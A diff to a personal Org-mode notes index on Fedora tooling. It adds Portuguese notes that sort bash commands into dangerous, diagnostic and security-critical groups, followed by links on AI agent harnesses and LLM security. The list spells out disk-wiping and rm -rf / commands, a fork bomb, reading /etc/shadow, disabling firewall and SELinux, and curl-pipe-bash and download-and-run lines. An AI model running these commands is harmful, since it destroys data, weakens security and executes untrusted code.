@@ -45,5 +45,100 @@ Enterprise managed policy automation for Brave, bloat cleanup (rewards/crypto/VP
 ** [[file:desktop-fedora-multimedia-converters-usage.org][Multimedia & Document Converters Guide (PDF, Images, Video, Audio, Office)]]
 Comprehensive guide and CLI reference for the FZL converter suite (=fzl-convert-pdf-file=, =fzl-pdf-merge=, =fzl-convert-image=, =fzl-img-merge=, =fzl-convert-video=, =fzl-convert-audio=, =fzl-convert-doc=, and universal =fzl-convert= dispatcher) on Fedora Linux.
 
+* https://book.the-turing-way.org/reproducible-research/reproducible-research/
 
+* Anotacoes Temporarias
+* Comandos Bash categorizados
+** 1. Perigosos
+   Comandos que podem causar danos irreversíveis ao sistema ou dados:
+   - Exclusão de arquivos e diretórios:
+     - `rm -rf /` (Remove todos os arquivos do sistema)
+     - `rm -rf *` (Remove todos os arquivos no diretório atual)
+     - `: > /dev/sda` (Sobrescreve o disco com dados vazios)
+     - `dd if=/dev/zero of=/dev/sda` (Apaga completamente o disco)
+     - `mkfs.ext4 /dev/sda` (Formata o disco, apagando todos os dados)
+   - Modificação de permissões ou arquivos críticos:
+     - `chmod 000 /` (Remove permissões do diretório raiz)
+     - `chown -R nobody:nobody /` (Altera o proprietário de todos os arquivos do sistema)
+   - Comandos de loop infinito:
+     - `:(){ :|:& };:` (Fork bomb, esgota os recursos do sistema)
+   - Parada ou reinicialização forçada:
+     - `shutdown -h now` (Desliga o sistema imediatamente)
+     - `reboot --force` (Reinicia o sistema sem seguir os procedimentos normais)
 
+** 2. Diagnóstico
+   Comandos usados para verificar o estado do sistema, mas que podem ser explorados para obter informações sensíveis:
+   - Informações do sistema:
+     - `uname -a` (Exibe informações do kernel e do sistema)
+     - `cat /etc/os-release` (Mostra a versão do sistema operacional)
+     - `df -h` (Exibe o uso de disco)
+     - `free -m` (Mostra o uso de memória)
+     - `top` ou `htop` (Monitora processos em tempo real)
+   - Rede:
+     - `ifconfig` ou `ip addr` (Exibe informações de interfaces de rede)
+     - `netstat -tuln` ou `ss -tuln` (Lista portas abertas e conexões)
+     - `ping` (Testa conectividade com um host)
+     - `traceroute` (Rastreia o caminho até um host)
+   - Logs do sistema:
+     - `dmesg` (Exibe mensagens do kernel)
+     - `journalctl` (Mostra logs do sistema)
+     - `cat /var/log/syslog` ou `cat /var/log/messages` (Exibe logs gerais)
+
+Estes comandos são usados para verificar o estado do sistema, mas podem ser explorados para obter informações sensíveis:
+
+** 3. Críticos com Relação à Segurança
+   Comandos que podem comprometer a segurança do sistema ou expor informações confidenciais:
+   - Exposição de senhas ou dados sensíveis:
+     - `cat /etc/shadow` (Exibe hashes de senhas, se permitido)
+     - `history` (Pode revelar comandos executados, incluindo senhas)
+     - `env` (Pode exibir variáveis de ambiente contendo dados sensíveis)
+   - Alteração de configurações de segurança:
+     - `iptables -F` (Remove todas as regras de firewall)
+     - `setenforce 0` (Desativa o SELinux)
+     - `passwd` (Pode alterar senhas de usuários)
+   - Acesso remoto:
+     - `ssh-keygen` (Gera chaves SSH, pode ser usado para acesso não autorizado)
+     - `scp` ou `rsync` (Transferência de arquivos, pode ser usado para exfiltração de dados)
+   - Execução de scripts ou binários não confiáveis:
+     - `curl http://example.com/script.sh | bash` (Executa um script remoto sem validação)
+     - `wget http://example.com/malware && chmod +x malware && ./malware` (Baixa e executa um binário malicioso)
+
+- **Modificação de permissões ou arquivos críticos:**
+  - `chmod 000 /` (Remove permissões do diretório raiz)
+  - `chown -R nobody:nobody /` (Altera o proprietário de todos os arquivos do sistema)
+
+- **Comandos de loop infinito:**
+  - `:(){ :|:& };:` (Fork bomb, esgota os recursos do sistema)
+
+- **Parada ou reinicialização forçada:**
+  - `shutdown -h now` (Desliga o sistema imediatamente)
+  - `reboot --force` (Reinicia o sistema sem seguir os procedimentos normais)
+* Ver se tem necessidade
+** comandos /fzl-command no harness
+   https://docs.github.com/pt/copilot/how-tos/copilot-cli/customize-copilot/add-custom-instructions
+** estrutura de uma boa skill
+   https://www.anthropic.com/research/equipping-agents-for-the-real-world-with-agent-skills
+   https://developers.openai.com/pt-BR/plugins/concepts/skills
+** harness engineering
+   https://www.thoughtworks.com/insights/blog/generative-ai/harness-engineering-agent-feedback-exploring-ai-coding-sensors
+   https://www.anthropic.com/research/demystifying-evals-for-ai-agents   
+   https://www.thoughtworks.com/insights/blog/generative-ai/beyond-vibe-coding-the-five-building-blocks-of-aI-native-engineering
+   https://openai.com/pt-BR/index/harness-engineering/   
+   https://www.anthropic.com/research/effective-harnesses-for-long-running-agents
+   https://genai.owasp.org/llmrisk/llm062025-excessive-agency/
+*** harness config
+    https://code.claude.com/docs/pt/settings
+** segurança
+   https://genai.owasp.org/resource/owasp-top-10-para-aplicacoes-de-llm-e-ia-generativa-2025/
+   https://docs.github.com/en/authentication/keeping-your-account-and-data-secure/removing-sensitive-data-from-a-repository
+   https://docs.github.com/en/code-security/concepts/secret-security/push-protection
+   https://openai.com/pt-BR/index/designing-agents-to-resist-prompt-injection/
+   https://www.microsoft.com/en-us/msrc/blog/2025/07/how-microsoft-defends-against-indirect-prompt-injection-attacks
+   https://portswigger.net/web-security/llm-attacks
+
+** tools for projects
+   https://openssf.org/projects/scorecard/
+
+   
+** papers
+   https://arxiv.org/pdf/2310.06770
